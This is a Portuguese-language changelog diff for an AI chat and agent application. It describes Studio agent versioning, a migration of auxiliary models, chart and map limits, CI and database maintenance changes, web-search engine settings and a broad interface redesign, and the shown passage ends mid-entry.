+  do agente, da execução e do pedido, nunca o texto da exceção.
+- O item "Agentes" da barra lateral agora fica sempre visível e abre a nova aba. Os agentes agendados (W4-4)
+  passam para `#/schedules`, com o item "Agentes agendados", que continua só aparecendo quando o recurso está
+  ligado; a página em si não mudou.
+- **Salvar no Studio cria uma versão.** `PUT /api/studio-agents/:id/graph` passa a gravar o próximo registro imutável
+  (v1, v2, …) por compare-and-set em `baseVersion` (a última versão que o cliente tem; `0` quando não há nenhuma).
+  Salvar o mesmo conteúdo da última versão não cria outra. `POST …/publish` agora fixa uma versão que já existe
+  (`{ version }`, 404 se não existir) e não cria versão. `GET /api/studio-agents/:id` devolve `latestVersion`. Quem é
+  dono ou editor pode executar qualquer versão salva, inclusive a última, sem publicá-la; a aba Executar diz qual versão
+  roda e, com mudanças não salvas, salva antes como a próxima versão.
+- No Studio, ao confirmar um conflito (409), "Recarregar e reaplicar" mescla campo a campo: a sua edição de um campo não
+  desfaz a edição de outra pessoa em outro campo do mesmo nó, e os campos que os dois mudaram ficam com o seu valor e
+  são listados.
+- Sair do Studio com mudanças não salvas (barra lateral, "Voltar", voltar do navegador) pergunta antes.
+- Ferramentas do nó "Agente com ferramentas": espaços Genie, índices de Vector Search, conexões MCP e funções do
+  Unity Catalog agora têm seletores com a lista da própria pessoa; o Studio só oferece os grupos que o nó consegue
+  executar (Genie One, Genie, Vector Search, Unity Catalog e MCP externo).
+- Os textos do Studio são carregados junto com o bloco do Studio, não no bundle principal.
+- A aba Agentes de Configurações agora aparece sempre para administradores (é onde fica a fila); o painel de agentes agendados dentro dela continua só com o recurso ligado.
+- **Título da sessão, classificador de intenção e rótulos de assets do DS agora usam o Claude Haiku 5.5.**
+  O Haiku 4.5 está sendo aposentado, então as chamadas auxiliares migraram para o 5.5 (uma única constante,
+  `AUX_FAST_MODEL`). Como o 5.5 rejeita `temperature`, essas chamadas não a enviam mais, e pedem o menor
+  esforço de raciocínio (`low`) para que o raciocínio oculto não consuma o orçamento minúsculo de tokens.
+  O timeout do classificador de intenção continua em 4s (ele é aguardado antes do primeiro token, e a meta
+  de primeiro token é p95 <= 4s); ao estourar, vale o resultado do regex, e o título continua caindo no
+  trecho da mensagem. A extração de memória usa o mesmo modelo auxiliar e também passa ao 5.5. O Haiku 4.5 segue no catálogo, desativado por padrão, para quem já o
+  escolheu. Só uma chamada real de título foi feita (2,14s); a distribuição de latência não foi medida. READMEs (en, pt-BR, es) atualizados.
+- **O gate do classificador de intenção entende espanhol e o orçamento do Haiku subiu de 60 para 150 tokens.**
+  Pedidos em espanhol (presentación, diapositivas, hoja de cálculo, informe, carta, imagen, logotipo, com e
+  sem acento) agora chegam ao classificador, e uma resposta sem texto por raciocínio oculto
+  (`finish_reason: length`) deixou de ser comum. O orçamento do título não mudou.
+
+- **Falhas do OpenJev e respostas truncadas do Haiku.** Um erro HTTP, timeout, erro de rede ou resposta
+  ilegível do OpenJev agora gera um aviso de log por tipo (a cada 10 minutos, sem o texto da mensagem), e o
+  Haiku segue decidindo. Uma resposta do Haiku cortada pelo limite de tokens (`finish_reason: length`) vale
+  como "sem resposta" (decidem os regex), mesmo que o JSON truncado pareça válido. Os substantivos de dados em
+  espanhol (datos, ventas, ingresos…) só contam junto de um possessivo ou verbo de consulta e nunca abrem o
+  gate sozinhos.
+- **Títulos de conversa sem emoji, mais profissionais** (`server/llm.ts`, `server/turn.ts`). O modelo auxiliar (Haiku 5.5)
+  agora recebe a instrução de gerar um título conciso e específico de 3 a 6 palavras, no idioma da conversa, em
+  sentence case, sem emoji, aspas ou ponto final. A saída passa por um sanitizador no servidor (`sanitizeTitle`) que
+  remove emoji/pictogramas (incluindo keycaps), aspas (latinas e CJK), pontuação final e espaços extras, e usa o início do prompt quando nada sobra ou o resultado não tem nenhuma letra. O
+  título provisório e o de fallback também deixam de ter emoji ("Nova conversa"). Títulos já gravados não são migrados.
+- **Mapa coroplético aceita todos os municípios.** O limite de linhas de um coroplético passou de 250 para 5.570 (o número de
+  municípios do IBGE, a maior camada que existe): um mapa dos 645 municípios de São Paulo agora traz os 645 valores. O mapa de
+  pontos mantém o seu limite de 500. Linhas além do limite não somem em silêncio: o chat e a figura do slide mostram quantas
+  ficaram sem desenhar. Um mapa dos 5.570 municípios do Brasil (cerca de 137 KB) cabe no slide e vai para o .pptx: o limite de tamanho da especificação
+  do coroplético passou de 48 KB para 144 KB (os demais tipos mantêm 48 KB) e um slide com mapa pode passar dos 60.000 caracteres,
+  com uma folga de 1,5 milhão de caracteres no total do deck. Um corte nunca cai no meio de uma figura. Um mapa que não cabe mais na folga do deck não some: vira a tabela
+  com as primeiras linhas e uma nota (pt/en/es) dizendo quantas linhas ficaram de fora.
+- **Gráficos em chunks sob demanda**: o núcleo do ECharts (232,5 KB gzip) carrega com o primeiro gráfico; heatmap, treemap, sankey, boxplot, funil e haltere carregam só quando aparecem, atrás do esqueleto. Se um chunk falhar, o bloco mostra a tabela, uma nota e **Tentar de novo**. O Recharts saiu do bundle inicial (de 690,0 para 579,7 KB gzip).
+- **O bloco de gráfico oferece só Gráfico e Tabela**: as alternativas de tipo (barras/linhas/área/pizza) saíram, porque um formato escrito para um tipo não vale para outro; mudar o tipo é um pedido ao modelo. Uma matriz (mapa de calor ou pivô) lê a tabela como tabela dinâmica.
+- Um gráfico que não pode ser desenhado (spec inválido, tipo de mapa antes do renderizador de mapas, série malformada) mostra os dados em tabela com uma nota discreta, em vez de quebrar o bloco.
+- **Candidatos de gráfico são conjuntos de dados neutros.** Não carregam mais `chartType`: o gêmeo em pizza sumiu e
+  pivot e mapa de calor viraram uma só matriz. Cada candidato traz descritores (forma, linhas, tipo dos rótulos,
+  sinais dos valores) e `describeCandidates` imprime só eles (nenhum rótulo, valor ou nome de grupo; o modelo já tem os dados da tool). Uma referência sem `type` não ganha tipo do servidor: vira tabela e `chart_spec` registra `unknown_type`; o `format` que chega ao renderizador é exatamente o do modelo. Os números não mudaram; o
+  arquivo de referência (`scripts/fixtures/analysis-candidates.golden.json`) foi regenerado (23 → 15 candidatos).
+- **Duplicatas:** o mesmo dado no mesmo tipo é descartado; o mesmo dado em outro tipo é mantido (e contado).
+- **Mapas pelo caminho do servidor:** um candidato com descritor geográfico alimenta `choropleth`/`pointmap` por
+  referência, conferido contra o índice de chaves.
+- **Séries de tempo guardam até 120 pontos** (`line`, `area`, `combo`; os demais tipos de série seguem em 30), de modo
+  que o zoom automático acima de 60 pontos finalmente pode disparar e uma série diária não é cortada após um mês.
+- **Gráfico de planilha com tipo desconhecido não vira mais barra.** O servidor nunca troca o tipo escolhido pelo modelo: um tipo
+  que não existe (ou ausente) exporta a tabela com uma nota, sem gráfico, e registra `unknown_type`. Os tipos v1 saem como antes.
+- **Barras e áreas 100% empilhadas mostram o eixo de 0% a 100%** (antes 0 a 1), a menos que o formato do modelo diga outra coisa.
+- **Textos do modelo no `.xlsx` perdem os caracteres que o XML 1.0 não permite** (controles C0, substitutos soltos, U+FFFE e U+FFFF):
+  um tipo de gráfico desconhecido com esses caracteres deixava a planilha impossível de reabrir. A limpeza é única e vale para todo texto
+  da planilha (títulos, notas, rótulos, células, nomes de série, formato do gráfico).
+- **Sankey de planilha: lista de fluxos ou matriz é decidido pela tabela.** Qualquer texto na primeira coluna de valor faz dela uma lista de fluxos
+  (origem, destino, valor); as linhas sem destino ou sem valor ficam fora do gráfico e uma nota diz quantas. Sem texto nenhum, é uma matriz, como antes.
+- **CI: job de E2E com mais folga de tempo**: o limite do job `e2e` (`.github/workflows/ci.yml`) passou de 25 para 45 minutos, porque a suíte (cerca de 777 testes) já levava 23-24 minutos e cada onda de 2.0 adiciona specs. O passo "Upload report" agora tolera execuções canceladas ou com timeout (`continue-on-error`), então um timeout aparece como timeout e não como erro de artefato.
+- **Job de E2E termina na CI**: o Playwright roda com 4 workers (`E2E_WORKERS` sobrescreve; 1 volta ao modo serial) em vez de 1. A suíte completa cai de cerca de 25 min (o timeout do job) para cerca de 8 min, com os mesmos 675 testes e o mesmo baseline.
+- **CI runs on PRs to `megabrain/ui-revamp` and is sharded.** The node suite and Playwright each run in 4 parallel shards
+  (`node tests/run.mjs --shard i/n`, `playwright --shard=i/n`), with the Playwright browser cache, and a `CI gate` job is
+  the single required check. Workers run focused tests locally; the gate is the CI run on the exact PR head
+  ([docs/operations.md §5.4](docs/operations.md#54-fast-iteration-loop-the-ci-run-is-the-gate)).
+- The OAuth app connection settings are hidden until schedules and budget usage ship. The admin card, the account-menu connection row and the admin "not working" line no longer appear, and the app no longer calls `/api/oauth-connection`. The routes, the capability check and the migration stay for a later version.
+- **Databricks CLI ≥ 1.20 passa a ser obrigatória (a partir da 2.0.0)**: a partir da 1.20 o único motor de bundle é o
+  direct (sem Terraform). O `deploy.sh` e o `deploy.ps1` agora param cedo, com erro claro e sem deployar nada, numa CLI
+  mais antiga (1.20 e 1.28 passam; a versão menor é comparada como número). O gate de release roda `bundle plan -o json`,
+  não só `bundle validate`. Docs (en, pt-BR, es) e CONTRIBUTING atualizados. Ideia de jcsn13.
+- **A fila de compartilhamentos de agentes saiu de Configurações ▸ Administração ▸ Agentes**: ela só existe na Central
+  de observabilidade.
+- **O catálogo conhece o nível de raciocínio `none` (sem pensar), a partir de uma sonda ao vivo.** Só os
+  modelos que aceitaram `none` e deixaram de raciocinar o recebem: GPT-6.1 Terra, GPT-6 Luna, GPT-5.6
+  Luna/Terra/Sol e Kimi K3 (`reasoning_effort: 'none'`), e os Claude Haiku 5.5, Sonnet 5 e Opus 5
+  (`thinking: disabled`) e Sonnet 5.5 (`thinking: between_tools`). Omitir `thinking` não desliga o
+  raciocínio em nenhum Claude, e o Opus 5.5 não tem como desligar. Os níveis que o usuário escolhe (baixo,
+  médio, alto) e o corpo enviado a cada modelo não mudam; `none` não é aceito vindo do cliente
+  (`server/llm.ts`, `scripts/probe/reasoning-effort.mjs`, `docs/probe/`).
+- O isolamento entre usuários ganha o caso `model_route` (a outra usuária não lê o registro): `isolation.test.js`
+  passa a ter 22 casos (inclui a gravação tardia só pela dona) e o CI espera `--expect server/isolation.test.js=22`; o
+  caso do leitor por compartilhamento ao vivo está em `isolation.live.test.js`.
+- **A manutenção por hora não tem mais timer: o banco pode suspender.** As varreduras de retenção, de chats
+  temporários, de compartilhamentos e a nova de turnos agora começam na primeira requisição autenticada depois de
+  uma hora, em segundo plano e nunca no caminho da requisição; sem requisições, nenhuma consulta ao banco. Um carimbo
+  gravado (`maintenance_last_sweep_at`) e um advisory lock fazem N instâncias iniciarem uma só rodada. Um
+  compartilhamento expirado já é ilegível na leitura, então a limpeza tardia é segura. A migração 0040 dá à
+  identidade de manutenção as políticas da varredura de turnos. Docs de operações atualizados em EN, pt-BR e es.
+- **O keep-alive do banco para quando o usuário fica ocioso (D52).** A aba visível deixa de chamar
+  `GET /api/keepalive` depois de 10 minutos sem entrada (clique, tecla, rolagem, toque), para o Lakebase poder
+  suspender com uma aba esquecida aberta; a primeira entrada depois disso volta a chamar na hora.
+
+- **O ping do keep-alive não inicia mais a manutenção (D52).** `GET /api/keepalive` deixou de acionar a manutenção
+  preguiçosa (`touchMaintenance()` em `server/middleware/auth.ts`): o app nunca acorda o banco só para limpeza.
+  Qualquer outra requisição autenticada continua acionando.
+- **Listener de rollback com folga sob o limite de 10 MB do Apps.** O `legacy.cjs` (caminho `APPKIT_BOOT=0`) tinha
+  1,4 KB de folga sob o gate de 9,5 MB; agora `pdf-parse` e `xlsx` vão para `legacy-vendor-*.cjs` ao lado dele
+  (legacy.cjs 9,53 MB → 4,14 MB). Mesmo código, mesmo gate, sem nova dependência; o teste de boot exige pelo menos 2 MB
+  de folga.
+- **Um único construtor do documento do slide (`shared/slideDocument.ts`).** A prévia, o editor e o quadro de
+  exportação do deck HTML agora montam o documento do slide pelo mesmo módulo, que concentra as regras do palco
+  1280×720, os tokens e o fallback de ativos. A saída da versão 1 é idêntica, byte a byte, à de antes, então nenhum
+  deck existente muda de aparência. O modo `check` acrescenta um CSP que bloqueia qualquer acesso à rede, base para
+  as próximas etapas de fidelidade ao design system.
+- **Cada slide vê o exemplo do design system do seu tipo.** Um slide de capa recebe a capa do design system, um de
+  encerramento o encerramento, e assim por diante (no máximo 3 exemplos por slide, até 12 mil caracteres cada). O tipo
+  vem do título do cartão, em português, inglês ou espanhol, ou de um rótulo gravado na importação: um design system
+  cujos cartões não têm tipo ganha os tipos numa única chamada barata ao importar. O primeiro slide de conteúdo é
+  gerado antes (é a âncora de estilo dos outros), e a capa vem logo depois.
+- **Um modelo que só varia a superfície mantém a sua.** Quando a capa de um design system é um `body` escuro e os demais
+  slides são claros, o slide gerado a partir dessa capa leva o fundo, a cor e o espaçamento do próprio exemplo.
+- As chamadas de slide agora usam streaming e prompt caching do gateway; o tipo de uso no ledger (`artifact` ou `chat`) é preservado (`streamChat` passa a respeitar `usageKind`).
+- **Os testes de banco exigem `PGPORT` explícito em vez de assumir a porta 55432.** Cerca de 70 arquivos de
+  teste tinham `env.PGPORT ||= '55432'`, a porta do Postgres de desenvolvimento local (`npm run local:up`), então
+  rodar a suíte sem o ambiente certo conectava nesse banco por engano. Agora todos chamam
+  `requirePgPort(env)` (`tests/helpers/requirePgPort.mjs`), que lança "PGPORT is not set…" quando a variável
+  falta, e `node tests/run.mjs` falha antes de iniciar qualquer arquivo. Um teste varre o código de teste e
+  falha se algum voltar a assumir a porta. Quem usa o banco local deve exportar `PGPORT=55432` (CONTRIBUTING
+  em en, pt-BR e es atualizado); a CI já publica o serviço nessa porta e agora a declara no passo de testes.
+  Só testes: o app e `scripts/local-postgres.sh` não mudam.
+- **Barra lateral: um botão "Fixar barra lateral" nos dois estados.** No modo que se esconde e aparece ao passar o mouse
+  agora há um controle claro para voltar a fixá-la expandida; o mesmo botão (com dica e `aria-pressed`) aparece na barra
+  fixada e na barra que aparece ao passar o mouse, funciona pelo teclado e a escolha continua salva.
+- **Configurações: a seção Admin não repete mais o selo "Admin".** Fica só o título da seção, com o ícone de escudo.
+- **Cabeçalho do chat sem o selo de custo mensal.** O gasto do mês continua na barra lateral; `/cost` abre um painel com o gasto
+  do mês, o gasto da conversa por tipo (respostas, imagens...) e os avisos de preço estimado ou sem preço configurado.
+- **As fontes sob a resposta viram um carrossel.** Em vez de uma grade com linhas de 3 cards, a faixa de
+  fontes é uma linha horizontal com 3 cards e cerca de 1/3 do próximo, o sinal de que há mais. Com mais
+  fontes do que cabem aparecem os botões de anterior/próximo; com 3 ou menos, não há prévia nem botões. Em
+  telas estreitas cabem menos cards inteiros (2, e 1 no celular), sempre com um pedaço do próximo. As setas
+  do teclado movem o foco entre os cards, e a lista tem semântica de lista para leitores de tela. O
+  "+N consultadas" continua atrás do botão, com o mesmo carrossel.
+- **A busca na web nativa é o motor padrão e o MCP gerenciado da Databricks deixa de aparecer nas listas de MCP.** O `system.ai.web_search`
+  é o backend da própria ferramenta nativa; já não é oferecido no seletor de ferramentas nem nas configurações como um MCP à parte.
+  MCPs de busca cadastrados pelo time (Tavily, Firecrawl etc.) continuam aparecendo como MCPs normais.
+- **Admins escolhem o motor de busca padrão na aba Ferramentas das configurações:** Nativo (padrão) ou um dos MCPs cadastrados no
+  catálogo. A escolha é do app inteiro (`app_settings.web_search_engine`, auditada como `web_search.engine`); o botão Web Search do
+  compositor, a decisão de cada turno e o Verificar passam a usar o motor escolhido. O kill-switch (`WEB_SEARCH_DISABLED=1`) e
+  `WEB_SEARCH_BACKEND=off` continuam valendo, e o custo da busca segue atribuído à mesma ferramenta.
+- **Correções da revisão:** o MCP gerenciado de busca também não reaparece ao digitar o nome na busca de conexões nem nas sugestões do
+  catálogo admin; quando o motor selecionado está comprovadamente fora do ar, o seletor de ferramentas mostra o aviso "Busca na web
+  indisponível" em vez de esconder o botão em silêncio; e o cache do motor deixa de ser sobrescrito por uma leitura iniciada antes de
+  uma atualização do admin.
+- `GET /api/shares/preview` devolve `authorCount`; `GET /api/shares` marca com `sourceOwnerOnly` o
+  compartilhamento feito por outra pessoa sobre uma conversa sua. `GET /api/artifacts` aceita os escopos
+  `shared_with_me` e `shared_by_me`.
+- Os códigos de erro dos compartilhamentos (`ephemeral_chat`, `copy_disabled`, `too_many_recipients`,
+  `image_unavailable`, `scim_unavailable` com `Retry-After` e os demais) têm texto em pt-BR, en e es.
+- `GET /api/shares/preview` passa a trazer `policy: { live, maxRole }`, e cada item de `GET /api/shares` traz
+  `sessionId` e `artifact` (o que o compartilhamento aponta). Não há migração.
+- **Ícones de Agentes e Custos do mockup.** A navegação lateral e as configurações usam o robô (Agentes) e as
+  moedas (Custos) do mockup; lupa, pasta, lua/sol, escudo, plug, usuários, cópia, link e sino também seguem os
+  traços do mockup, com a mesma espessura dos demais ícones.
+- **Barras de custo alinhadas.** Na aba Custos, o valor e a porcentagem vêm antes da barra, numa coluna fixa
+  alinhada à direita: todas as barras começam e terminam no mesmo ponto.
+- **Foco do chat no contêiner arredondado.** O anel retangular dentro do campo some; o foco por teclado aparece
+  como contorno (cor do token de foco) em volta de todo o contêiner arredondado.
+- **Seta dos selects afastada da borda.** Todo `<select>` nativo desenha a mesma seta, recuada da borda, e o
+  texto nunca passa por baixo dela (`client/src/index.css`).
+- **"Disponível" centralizado com o botão Verificar** na lista de resolução da busca na web (Ferramentas do admin).
+- **Nova identidade visual: acento índigo, botões primários em tinta e IBM Plex.** A camada de tokens
+  (`client/src/styles/tokens.css`) troca a paleta vermelha por índigo nos dois temas, com os papéis novos `--raised`,
+  `--action`/`--on-action`, `--code-bg`, `--chart-neg` e o gradiente `--spectrum`, a escala de texto de sete passos (mínimo
+  12 px, com `reading` 15,5/26) e os raios e tempos de movimento do novo desenho. Os nomes dos papéis não mudam, então
+  nenhum componente muda. Quatro cores do desenho foram escurecidas para atingir contraste AA (`--faint` nos dois temas,
+  `--warning` e `--success` no claro). A fonte passa a ser IBM Plex Sans, Serif e Mono, empacotada com o aplicativo
+  (pacotes `@fontsource`): não há mais chamada ao Google Fonts. A marca do prisma e o favicon foram redesenhados. O tema
+  padrão agora segue o sistema (`system`); quem já escolheu claro ou escuro mantém a escolha. Um teste novo
+  (`dsIsolation.test.ts`) garante que slides, documentos, planilhas e prévias do design system não leem tokens do
+  aplicativo.
+- **Nova casca do aplicativo: barra lateral, barra superior, histórico e avisos.** A barra lateral passa a 256 px, com a
+  marca, "Nova conversa", a busca, os atalhos e as conversas em grupos de tempo; cada projeto ganha um ponto de cor
+  derivado do seu id (oito tokens `--project-0` a `--project-7`, `lib/projectColor.ts`). No rodapé, todo usuário vê o
+  próprio gasto do mês (a mesma fonte do taxímetro, `/api/usage/summary`), o nome, o botão de tema claro/escuro e as
+  configurações. Recolhida, ou com a janela até 1100 px, a barra vira um trilho de 64 px; passar o mouse ou focar o
+  trilho abre a barra completa por cima do conteúdo (Esc fecha), e até 760 px ela é uma gaveta. A barra superior (54 px)
+  deixa de mostrar os seletores de modelo e de ferramentas (eles vão para o compositor), aceita trilha de navegação,
+  alternância do painel de artefatos e ações, e o taxímetro vira um selo com o gasto da conversa que abre o mesmo
+  detalhamento de antes. Os avisos viram uma pílula de tinta no rodapé, com ação opcional. Os botões primários do
+  histórico passam a usar a tinta (`--action`).
+  O painel que a barra lateral abre ao passar o mouse no trilho fica invisível (não mais `inert`) enquanto recolhido, e a
+  sobreposição de voz mostra a marca e o nome do modelo da conversa ativa.
+  O cartão de gasto do mês na barra lateral agora mostra o erro (com "Tentar de novo") e, se já havia um valor, o mantém
+  marcado como desatualizado; só a resposta mais recente é aplicada, então uma resposta lenta e antiga não sobrescreve o
+  total novo. O ícone de ferramentas do compositor deixa de ser uma imagem vermelha e passa a usar a cor do texto do
+  tema, e o selo de custo no celular anuncia o gasto da conversa ativa, como no desktop.
+- **Thread e mensagens no novo visual.** Cada resposta ganha um cabeçalho com a marca e a linha "com Genie Agents,
+  Python e Vector Search", montada a partir das ferramentas que o turno usou. O raciocínio e as chamadas de
+  ferramenta viram um cartão recolhível com a linha do tempo das etapas: tempo por etapa, o SQL gerado pelo Genie
+  ("Ver SQL gerado") e o código Python ("Ver código") atrás de um link, e a varredura em espectro enquanto o
+  turno trabalha (parada com movimento reduzido). O texto da resposta usa o tamanho de leitura, o balão do
+  usuário segue o novo formato e o botão "Salvar e regenerar" passa a ser o botão primário em tinta. No rodapé,
+  as ações ficam na ordem copiar, regenerar, ouvir, exportar PDF e versões ("2 de 2"), e a linha de metadados
+  mostra a marca do provedor com o nome do modelo, os tokens e o custo. Sem botões de ramificar nem de
+  avaliar.
+- **O compositor e os seletores foram redesenhados.** A mensagem agora fica num cartão elevado com o botão Enviar em tinta (neutro), e os seletores saíram do cabeçalho para dentro dele: o botão de ferramentas mostra os ícones do que está ligado e a contagem, as fontes escolhidas (Genie Agents, Vector Search, funções do Unity Catalog) viram chips removíveis acima da caixa, e há um seletor de estilo de resposta que grava o `system_prompt` do chat. O seletor de modelo mostra a marca de cada provedor, a etiqueta "Padrão", a descrição e barras de custo relativo, e o raciocínio ganhou a opção Automático (não envia nenhum esforço). O modo de voz virou um diálogo com foco, Esc e a marca do modelo.
+- **A tela inicial (nova conversa) segue a nova identidade.** Saudação em tamanho de destaque com a pergunta
+  "O que vamos analisar?", linha de apoio, três cartões de início (Analisar dados, Criar um artefato, Pesquisar
+  documentos) que preenchem o campo de mensagem, e um seletor opcional para começar dentro de um projeto, com
+  teclado e foco tratados (setas, Esc, retorno do foco). Os 4–6 atalhos anteriores deram lugar aos três cartões.
+  "Continue de onde parou" mostra as conversas recentes do próprio usuário (sem miniaturas nem dados fictícios).
+- **Painel dos estúdios e editor de apresentações no novo desenho.** O cabeçalho do painel agora mostra o ícone do tipo,
+  o nome com a linha "Apresentação · N slides", desfazer e refazer (no deck, durante a edição), o botão de exportar
+  em tinta (`--action`/`--on-action`) e fechar. A largura do painel passa a vir de `--panel-w` (`min(46vw, 760px)`,
+  mínimo de 420 px); até 1100 px ele flutua sobre o chat como diálogo, com laço de foco, e abaixo de 768 px ocupa a
+  tela inteira. No editor do deck, a barra de ferramentas vira uma trilha vertical ao lado da tela, a coluna da esquerda
+  ganha as abas Slides e Camadas (navegáveis por teclado, com a árvore de elementos acessível por teclado) e a coluna da
+  direita vira o painel Design. Ao selecionar um elemento, uma barra rápida oferece "Ajustar com IA", "Mais executivo",
+  "Encurtar" e "Traduzir" sobre a IA de escopo de elemento que já existia, com a prévia Aceitar/Descartar de sempre. Os
+  slides continuam renderizando pelo design system carregado, sem tokens do aplicativo. Sem seletor de versões,
+  comentários nem presença, e sem botão de compartilhar no painel.
+- **Configurações com a nova identidade.** O modal ganha o painel arredondado e a navegação lateral com o
+  grupo "Sua conta" (Preferências, Conexões MCP, Skills, Design system) e o grupo de administração com o selo
+  "Admin". O tema tem três opções (Sistema, Claro, Escuro), o modelo de imagem sai de "Avançado" e mostra a
+  marca do provedor, as conexões MCP usam a marca MCP e os botões primários passam a ser de tinta
+  (`bg-action`).
+- **Página de Custos redesenhada (admin).** Os totais viram quatro cartões (total no período, pessoas, por pessoa e
+  DBUs), calculados só com os dados que a página já tinha: pessoas e média por pessoa vêm da visão "Por pessoa" do mesmo
+  período, que agora é pedida uma vez por período, qualquer que seja a aba. O gráfico de barras dá lugar a linhas de
+  participação (top 10 por custo, com a fatia de cada uma), no padrão do novo visual; na aba "Por modelo", cada linha, na
+  lista e na tabela, mostra a marca do provedor, deduzida do nome do endpoint. Período e abas viram controles segmentados
+  e os botões primários (como "Tentar de novo") passam a usar a cor de ação em tinta, nos temas claro e escuro.
+  A página continua só para administradores.
+- **Projetos e Agentes com a nova identidade visual.** A página do projeto ganha trilha de navegação
+  (Projetos / nome), ponto de cor derivado do projeto, avatares dos membros, o botão "Compartilhar projeto"
+  (leva ao formulário de membros) e uma barra "Nova conversa neste projeto"; as conversas ficam na coluna
+  principal e Instruções, Arquivos e Membros na coluna lateral. A lista de agentes agora é uma grade de
+  cartões com busca, filtros por status com contagens reais e um painel de detalhes (prompt, modelo com a
+  marca do provedor, ferramentas, agenda, permissões e todas as ações) que prende o foco, fecha com Esc e
+  devolve o foco ao cartão. O seletor de modelo do editor de agentes mostra a marca do provedor. Os botões
+  primários dessas telas passam a usar a cor de ação (tinta). Sem mudanças de API.
+- **Blocos do chat no novo visual.** Gráficos, tabelas, imagens e insights ganham o mesmo quadro, com título e
+  subtítulo no alto e a exportação em PNG no rodapé. O gráfico passa a ter um seletor de visualização que só
+  oferece os tipos que os próprios dados comportam (barras, linhas, área, pizza, quando há uma série de valores
+  não negativos, e a aba "Tabela" com as mesmas linhas); trocar de tipo e voltar não perde nada. O cartão de
+  apresentação mostra o primeiro slide como miniatura; planilha e documento mostram o ícone do tipo, sem
+  miniatura inventada, e o botão principal de cada cartão e das perguntas do deck passa a ser em tinta. As
+  opções das perguntas de esclarecimento viram chips operáveis pelo teclado (setas para escolha única, Espaço
+  para múltipla), e as respostas continuam salvas no bloco.
+- **Os estúdios de documento e de planilha ganharam o novo layout.** Os dois abrem como painel ao lado do chat
+  (acima de 1100 px), como camada sobre o chat entre 768 e 1100 px e em tela cheia no celular, com o mesmo
+  cabeçalho do estúdio de apresentações: ícone, nome, tipo com a contagem ("Documento · 312 palavras",
+  "Planilha · 3 abas"), Editar e o botão Exportar em tinta. No documento, a barra de formatação agora tem o menu
+  "Estilo do texto" e a página aparece em papel branco nos dois temas, como sairá no .docx. Na planilha, a barra
+  de fórmulas ocupa a largura toda, as abas ficam embaixo com a legenda das cores das células, e as ações de IA
+  (Pedir à IA, Adicionar variação %, Gráfico da seleção e, quando há fórmula, Explicar fórmula) ficam ancoradas ao intervalo selecionado, abrem com as setas do teclado e fecham com Esc, em vez de numa barra
+  fixa; elas enviam o mesmo pedido de ajuste de sempre, com o intervalo selecionado no texto. A planilha continua
+  somente leitura e não há modo de sugestão, versões nem comentários. O botão Compartilhar só aparece quando o
+  estúdio recebe o gesto de compartilhar.
+- **Configurações de administração e do design system no novo visual.** A tabela de modelos agora mostra a marca do
+  provedor em cada linha (no lugar da bolinha colorida), a origem do preço (tabela curada ou negociado) e uma chave
+  «Ativo» por modelo: desligar tira o modelo do seletor de todos, como o antigo botão de remover, e a linha continua na
+  lista para desfazer com um clique. Ferramentas ganha duas listas («Ligadas por padrão» e «Catálogos para escolher em
+  cada conversa»), com os cartões de busca na web, memória e MCP Apps dentro delas. «Administradores» vira «Acesso e
+  políticas»: administradores como etiquetas no campo de adição, e links externos para a documentação de guardrails do AI
+  Gateway e de orçamentos do Databricks. O design system passa a ter um seletor e três abas (Marca, Ativos, Gráficos) sobre
+  os dados que o modelo já carrega: cores, fontes, logo, ícones e as cores das séries dos gráficos. Nenhuma ação foi
+  removida: reordenar, editar, duplicar, publicar para a organização, excluir, importar pasta ou arquivos e baixar o kit
+  continuam disponíveis. Os botões primários dessas telas usam a tinta (`--action`).
+- **A nova interface funciona como um app só, em 1440 e em 390 px.** A tela inicial passa a mostrar o seletor de
+  projeto, o campo de mensagem centralizado e as conversas recentes; a barra do topo mostra o projeto como
+  caminho, o botão do painel de artefatos e "Compartilhar". Compartilhar (no deck e na barra do topo) coloca a
+  conversa em um projeto e abre os membros; uma conversa que já está num projeto vai direto aos membros. Cada
+  projeto tem uma só cor, derivada do id, na tela inicial, na barra lateral e nas telas de projetos. Em larguras
+  de 768 a 1100 px o painel do deck ganha um fundo escurecido que fecha ao clique e com Esc, devolvendo o foco.
+  Em Configurações > Preferências aparecem o modelo e as ferramentas com que uma nova conversa começa e a
+  velocidade da leitura em voz alta. Toda tela tem um único título de página (`h1`), e o teste de acessibilidade
+  cobre também projetos, agentes e custos.
+- **"Compartilhar" também nos estúdios de documento e de planilha.** O botão já aparecia no deck; agora faz a
+  mesma coisa nos três: uma conversa pessoal abre a escolha de projeto e depois os membros, e uma conversa que já
+  está num projeto vai direto aos membros. Se a lista de projetos ainda está carregando, o clique espera por ela
+  em vez de levar à tela de Projetos; se ela falha, aparece um aviso e você continua na conversa.
+- **Guia do usuário e README descrevem a interface da versão 2.0.0.** O guia (`docs/user-guide.md`, com as cópias em
+  pt-BR e es) foi atualizado nas seções que o redesenho mudou: a barra superior (título ou trilha, Compartilhar, selo de
+  custo, painel de artefatos) e a nova seção "Compartilhar uma conversa"; a barra lateral com o gasto do mês, os pontos de
+  cor dos projetos, o tema e o trilho; a tela inicial com os três cartões e as conversas recentes; os seletores de modelo,
+  ferramentas e estilo de resposta dentro do compositor e os atalhos `/deck`, `/memo`, `/planilha`, `/imagem`, `/genie` e
+  `/python`; o cartão de etapas das respostas; o seletor de visualização do gráfico com a aba Tabela (no lugar de "Ver
+  dados"); os cartões de artefato; o painel dos estúdios, as ações rápidas na seleção do deck, as ações de IA e "Explicar
+  fórmula" na planilha e o Compartilhar nos três estúdios; os padrões para novas conversas e a velocidade da leitura em voz
+  alta; a tabela de modelos com as marcas dos provedores, as abas Marca, Ativos e Gráficos do design system e a página
+  Acesso e políticas; e a cor dos projetos. Os seletores do cabeçalho, que não existem mais, saíram do texto.
+- **Capturas de tela no README.** Os três README (`README.md`, `README.pt-BR.md`, `README.es.md`) ganham a seção
+  "Screenshots" com imagens em `docs/screenshots/` (início, conversa em tema claro e escuro, Estúdio de Slides, Estúdio de
+  Planilhas e dois quadros de 390 px), geradas contra o servidor de fixtures, sem dados reais. Os trechos do README sobre o
+  taxímetro e os passos de ferramenta seguem a nova interface.
+- **Custos (organização)**: o detalhamento por recurso, modelo, pessoa ou tag agora aparece logo abaixo dos cartões de resumo, já na primeira tela. O bloco de custo da busca na web, visível só para administradores, passou para depois do detalhamento.
+- **Editor de slides: painel Design no nível do slide e foco visível na prévia.** Com nenhum elemento selecionado, o painel
+  Design agora mostra a seção "Slide N": fundo com as cores do design system ativo, margens do slide (superior, direita,
